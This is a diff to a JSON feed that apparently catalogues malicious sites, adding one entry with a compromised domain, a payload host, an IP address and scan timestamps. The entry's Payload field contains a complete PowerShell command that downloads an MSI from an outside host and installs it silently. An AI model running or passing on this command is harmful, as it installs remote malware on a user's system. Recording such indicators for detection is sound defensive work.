@@ -61,5 +61,24 @@
     ],
     "ReportId": "cmxpegxor003t0omlqg4yek2r",
     "ScannedAt": "2026-12-16T00:36:26.070000+00:00"
+  },
+  {
+    "UrlDomain": "drillbitsusa.com",
+    "DeliveryUrl": [
+      "1trues.com"
+    ],
+    "PayloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "IP": [
+      "129.121.81.107"
+    ],
+    "Related": [],
+    "Payload": "$f=\"$env:TEMP\\$([guid]::NewGuid().ToString('N').Substring(0,10)).msi\";iwr \"https://1trues[.]com/x\" -OutFile $f -UseBasicParsing;cmd /c msiexec /i $f /qn;exit",
+    "ResolvedDownloadUrl": [
+      "https://1trues.com/x"
+    ],
+    "ReportId": "cmxpfjg1h007j0omlfjlahvwi",
+    "ScannedAt": "2026-12-16T01:06:22.895000+00:00"
   }
 ]
